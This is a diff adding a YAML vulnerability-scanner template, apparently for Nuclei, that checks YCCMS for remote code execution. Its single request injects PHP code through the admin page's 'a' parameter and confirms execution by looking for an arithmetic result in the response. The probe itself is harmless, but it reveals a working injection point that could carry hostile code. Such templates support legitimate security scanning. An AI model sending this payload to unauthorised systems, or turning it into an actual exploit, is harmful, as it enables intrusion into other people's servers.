@@ -1,0 +1,21 @@
+id: yccms-rce
+info:
+    name: yccms-rce
+    author: xlens
+    severity: high
+    reference:
+        - https://blog.csdn.net/qq_36374896/article/details/84839891
+    tags: xlens-seed,yccms-rce
+variables:
+    r: '{{rand_int(800000000,1000000000)}}'
+    r1: '{{rand_int(800000000,1000000000)}}'
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/admin/?a=Factory();print({{r}}%2b{{r1}});//../'
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - contains(body, to_string(to_string((to_number(r) + to_number(r1)))))
